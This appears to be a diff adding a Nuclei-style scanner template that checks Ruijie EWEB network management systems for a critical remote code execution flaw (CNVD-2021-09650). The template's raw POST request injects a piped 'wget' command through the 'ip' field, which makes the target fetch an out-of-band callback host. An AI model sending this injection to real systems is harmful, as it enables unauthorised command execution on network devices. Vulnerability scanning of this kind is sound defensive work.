@@ -1,0 +1,27 @@
+id: CNVD-2021-09650
+info:
+  name: Ruijie Networks-EWEB Network Management System - Remote Code Execution
+  severity: critical
+  tags:
+  - cnvd
+  - cnvd2021
+  - ruijie
+  - rce
+  - vuln
+requests:
+- raw:
+  - 'POST /guest_auth/guestIsUp.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+
+    mac=1&ip=127.0.0.1|wget {{interactsh-url}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - http
